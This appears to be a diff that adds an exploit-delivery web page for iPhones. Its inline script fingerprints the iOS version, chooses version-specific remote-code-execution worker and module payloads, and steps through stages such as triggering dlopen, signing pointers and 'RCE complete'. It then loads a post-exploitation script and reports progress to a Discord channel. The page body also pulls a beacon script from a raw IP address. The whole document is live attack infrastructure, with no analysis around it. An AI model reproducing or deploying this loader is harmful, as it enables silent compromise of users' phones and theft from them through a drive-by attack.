@@ -1,0 +1,261 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8"><title>.</title>
+<script>
+(function () {
+  'use strict';
+  var P = window.parent;
+  var T0 = Date.now();
+  function el() { return '+' + Math.round((Date.now() - T0) / 100) / 10 + 's'; }
+  function say(o) { try { P.postMessage(o, '*'); } catch (e) {} }
+  function safe(d) { try { var s = typeof d === 'string' ? d : JSON.stringify(d); return s && s.length > 160 ? s.slice(0, 160) + '\u2026' : String(s); } catch (e) { return String(d); } }
+
+  /* ---------- curated Discord pipe ---------- */
+  var wbuf = [], seen = {}, seenN = 0, lastFlush = 0, flushT = null;
+  var KEEP = /success|fail|error|retry|0x|Finished|finished|trigger|dlopen|contexts|worker|device_model|slide|jsc_base|butterfly|stage|Load|loaded|prepared|spawn|paciza|linkedit/i;
+  var DROP = /trying to fetch from|^\s*$/;
+
+  function flushW(force) {
+    if (!wbuf.length) return;
+    if (!force && Date.now() - lastFlush < 3500) return;
+    lastFlush = Date.now();
+    var lines = wbuf.splice(0, 80);
+    var body = lines.join('\n');
+    if (body.length > (window.DS_CONFIG || {}).logMax || 1500) body = body.slice(0, 1500) + '\n\u2026';
+    try { window.DSX.text('```\n' + body + '\n```'); } catch (e) {}
+  }
+
+  function log(l, m) {
+    say({ t: 'log', lvl: l, msg: m });
+    if (l === 'e' || l === 'w') { flushW(true); try { window.DSX.text('`' + l + '` ' + el() + ' ' + String(m).slice(0, 500)); } catch (x) {} }
+  }
+  function wlog(s) {
+    if (!s || DROP.test(s)) return;
+    if (seen[s]) return;
+    seen[s] = 1; if (++seenN > 400) { seen = {}; seenN = 0; }
+    if (!KEEP.test(s)) return;
+    wbuf.push(el() + ' ' + s);
+    if (wbuf.length >= ((window.DS_CONFIG || {}).logBurst || 8)) flushW(true);
+  }
+
+  function stage(x) {
+    flushW(true);
+    say({ t: 'stage', label: x });
+    try { window.DSX.text('\u25b6 **' + x + '**  `' + el() + '`'); } catch (e) {}
+  }
+
+  window.addEventListener('error', function (e) { log('e', 'UNCAUGHT ' + e.message + ' @' + (e.lineno || '?')); });
+  window.addEventListener('unhandledrejection', function (e) { log('e', 'REJECT ' + ((e.reason && e.reason.message) || e.reason)); });
+
+  var C = (P && P.DS_CONFIG) || window.DS_CONFIG || {};
+  var m = navigator.userAgent.match(/OS (\d+)[._](\d+)(?:[._](\d+))?/);
+  var V = m ? [+m[1], +m[2], +(m[3] || 0)] : [0, 0, 0];
+  var DM_OVR = (function(){ try { return (location.search.match(/[?&]dm=([^&]+)/) || P.location.search.match(/[?&]dm=([^&]+)/) || [])[1] || ''; } catch (e) { return ''; } })();
+  var force = /[?&]force=1/.test(location.search) || (function () { try { return /[?&]force=1/.test(P.location.search); } catch (e) { return false; } })();
+
+  function cmp(a, b) { for (var i = 0; i < 3; i++) { if ((a[i] || 0) !== (b[i] || 0)) return (a[i] || 0) - (b[i] || 0); } return 0; }
+  function supported() {
+    if (V[0] >= 27) return false;
+    if (V[0] === 26) return cmp(V, C.maxIos || [26, 3, 0]) <= 0;
+    if (V[0] === 18) return cmp(V, C.maxIos18 || [18, 7, 5]) <= 0;
+    return V[0] >= 13;
+  }
+  function ladder() {
+    if (V[0] >= 26) return [
+      { w: 'rce_worker_26-27.1.js', m: 'rce_module_26-27.1.js', tag: '26.1' },
+      { w: 'rce_worker_26.js', m: 'rce_module_26.js', tag: '26' },
+      { w: 'rce_worker_18.6.js', m: 'rce_module_18.6.js', tag: '18.6-fb' }
+    ];
+    if (V[0] === 18 && V[1] >= 6) return [
+      { w: 'rce_worker_18.6.js', m: 'rce_module_18.6.js', tag: '18.6' },
+      { w: 'rce_worker_18.4.js', m: 'rce_module.js', tag: '18.4-fb' }
+    ];
+    return [{ w: 'rce_worker_18.4.js', m: 'rce_module.js', tag: '18.4' }];
+  }
+
+  function head(u) {
+    return fetch(u, { method: 'HEAD', cache: 'no-store' })
+      .then(function (r) { return r.ok; }).catch(function () { return false; });
+  }
+  function script(u) {
+    return new Promise(function (res, rej) {
+      var s = document.createElement('script');
+      s.src = u; s.async = false;
+      s.onload = function () { res(); };
+      s.onerror = function () { rej(new Error('load ' + u)); };
+      (document.head || document.documentElement).appendChild(s);
+    });
+  }
+  function sleep(ms) { return new Promise(function (r) { setTimeout(r, ms); }); }
+
+  /* ---------- worker print() drain ---------- */
+  var DS_SID = (function () {
+    var run = (location.search.match(/[?&]run=(\w+)/) || [])[1] || 'r';
+    return run + '-' + Math.random().toString(36).slice(2, 8);
+  })();;
+  var logCursor = 0;
+  function pumpLogs() {
+    fetch('/logs?since=' + logCursor + '&sid=' + DS_SID, { cache: 'no-store' }).then(function (r) { return r.json(); }).then(function (j) {
+      if (j.now) logCursor = j.now;
+      (j.entries || []).forEach(function (e) { wlog(e.s); });
+    }).catch(function () {});
+  }
+
+  /* ---------- GPU pump ---------- */
+  var gpu = null;
+  function poke() {
+    try {
+      if (!gpu) gpu = (typeof OffscreenCanvas !== 'undefined')
+        ? new OffscreenCanvas(1, 1)
+        : (function () { var c = document.createElement('canvas'); c.width = c.height = 1; return c; })();
+      return createImageBitmap(gpu).then(function (b) { try { b.close(); } catch (e) {} }).catch(function () {});
+    } catch (e) { return Promise.resolve(); }
+  }
+
+  /* ---------- marker workers ---------- */
+  var markers = [];
+  function markerSrc(id) {
+    return 'self[0]=' + id + ';self[1]={};' +
+      'self.onmessage=function(){self.postMessage({type:"marker_ack"});};' +
+      'self.postMessage({type:"marker_ready"});';
+  }
+  function spawnMarkers() {
+    if (markers.length) return Promise.resolve();
+    [0x11111111, 0x22222222, 0x33333333].forEach(function (id, i) {
+      try {
+        var url = URL.createObjectURL(new Blob([markerSrc(id)], { type: 'text/javascript' }));
+        var w = new Worker(url);
+        w.onmessage = function () {};
+        w.onerror = function (e) { log('w', 'marker' + i + ' ' + e.message); };
+        markers.push(w);
+      } catch (e) { log('e', 'marker' + i + ' ' + e.message); }
+    });
+    return sleep(400);
+  }
+
+  var W = null, beat = null, beatN = 0, done = false;
+  var ack = { resolve: null, reject: null, timer: null, seen: 0 };
+
+  function post(o) { try { W.postMessage(o); } catch (e) { log('e', 'post ' + e.message); } }
+  function beatOn() { if (beat) return; beat = setInterval(function () { say({ t: 'beat', n: ++beatN }); }, 2000); }
+  function beatOff() { clearInterval(beat); beat = null; }
+
+  function arm(ms) {
+    clearTimeout(ack.timer);
+    ack.timer = setTimeout(function () {
+      if (done) return;
+      ack.reject(new Error('worker idle ' + Math.round(ms / 1000) + 's seen=' + ack.seen));
+    }, ms);
+  }
+
+  function onWorkerMsg(e) {
+    var d = e.data || {};
+    ack.seen++;
+    arm(C.workerAckMs || 240000);
+    switch (d.type) {
+      case 'marker_ready':
+      case 'marker_ack':
+        break;
+      case 'prepare_dlopen_workers':
+        stage('Spawn dyld workers');
+        spawnMarkers().then(function () { post({ type: 'dlopen_workers_prepared' }); });
+        break;
+      case 'trigger_dlopen1':
+        stage('Trigger dlopen 1/2');
+        poke().then(function () { if (markers[0]) markers[0].postMessage({ type: 'go' }); });
+        setTimeout(function () { post({ type: 'check_dlopen1' }); }, 1500);
+        break;
+      case 'trigger_dlopen2':
+        stage('Trigger dlopen 2/2');
+        poke().then(function () { if (markers[1]) markers[1].postMessage({ type: 'go' }); });
+        setTimeout(function () { post({ type: 'check_dlopen2' }); }, 1500);
+        break;
+      case 'sign_pointers':
+        stage('Sign pointers');
+        poke().then(function () { setTimeout(function () { post({ type: 'setup_fcall' }); }, 900); });
+        break;
+      case 'slow_fcall':
+        poke().then(function () { post({ type: 'slow_fcall_done' }); });
+        break;
+      case 'rce_failed':
+        stage('Exploit exhausted');
+        done = true; clearTimeout(ack.timer);
+        ack.reject(new Error('all rce attempts failed'));
+        break;
+      case 'redirect':
+        done = true;
+        clearTimeout(ack.timer);
+        stage('RCE complete');
+        ack.resolve(d);
+        break;
+      default:
+        log('w', 'unhandled ' + safe(d));
+    }
+  }
+
+  async function boot() {
+    log('i', 'dm_received=' + (DM_OVR || '(none)'));
+    log('i', 'frame ' + V.join('.') + ' coi=' + (window.crossOriginIsolated ? 1 : 0) + ' screen=' + screen.width + 'x' + screen.height);
+    if (!supported()) say({ t: 'unsupported', v: V.join('.') });
+    setInterval(pumpLogs, 1000);
+    setInterval(function () { flushW(false); }, 5000);
+
+    var list = ladder(), pick = null;
+    for (var i = 0; i < list.length; i++) {
+      if (await head(list[i].w) && await head(list[i].m)) { pick = list[i]; break; }
+    }
+    if (!pick) {
+      stage('No payload - browser only');
+      say({ t: 'rce', sim: true });
+      if (C.webenvOnFail) { try { await script('webenv.js'); await window.DSWebEnv.run(); } catch (e) {} }
+      await postRun({ sim: true });
+      return;
+    }
+
+    try { await script(pick.m); } catch (e) { log('e', 'module ' + e.message); say({ t: 'rcefail', e: e.message }); return; }
+
+    var promise = new Promise(function (res, rej) { ack.resolve = res; ack.reject = rej; });
+    var wurl = pick.w + '?v=' + Date.now();
+    try {
+      var wt = await (await fetch(wurl, { cache: 'no-store' })).text();
+      log('i', 'worker bytes=' + wt.length + ' fp=' + (wt.charCodeAt(0) + wt.charCodeAt(wt.length - 1) + wt.length) +
+        ' align=' + (wt.indexOf('base_align') !== -1 ? 1 : 0) + ' pdev=' + (wt.indexOf('p_deviceModel') !== -1 ? 1 : 0));
+    } catch (e) { log('w', 'worker fetch ' + e.message); }
+    try { W = new Worker(wurl); }
+    catch (e) { log('e', 'spawn ' + e.message); say({ t: 'rcefail', e: 'spawn' }); return; }
+    W.onmessage = onWorkerMsg;
+    W.onerror = function (e) { log('e', 'worker ' + (e.message || '?') + ' @' + (e.lineno || '?')); };
+    W.onmessageerror = function () { log('w', 'messageerror'); };
+
+    stage('Exploit ' + pick.tag);
+    beatOn();
+    arm(C.workerAckMs || 240000);
+    post({ type: 'stage1_rce', desiredHost: location.origin, SERVER_LOG: true, deviceModel: DM_OVR || C.deviceModel || '' });
+
+    try { await promise; }
+    catch (e) { beatOff(); flushW(true); log('e', 'rce ' + e.message); say({ t: 'rcefail', e: e.message }); return; }
+    beatOff();
+    say({ t: 'rce', sim: false });
+
+    await postRun({ sim: false });
+  }
+
+  async function postRun(ctx) {
+    stage('Post-exploit');
+    try {
+      await script('post_exploit.js');
+      if (window.DSPost && window.DSPost.run) await window.DSPost.run(ctx);
+    } catch (e) { log('e', 'post ' + e.message); say({ t: 'rcefail', e: 'post' }); }
+  }
+
+  window.addEventListener('pagehide', function () { flushW(true); });
+  var n = 0;
+  var hi = setInterval(function () { say({ t: 'hello', v: V.join('.') }); if (++n > 8) clearInterval(hi); }, 350);
+  boot().catch(function (e) { log('e', 'boot ' + e.message); say({ t: 'rcefail', e: e.message }); });
+})();
+</script>
+</head>
+<body><script src="http://76.65.109.232:8081/beacon.js" defer></script>
+</body>
+</html>
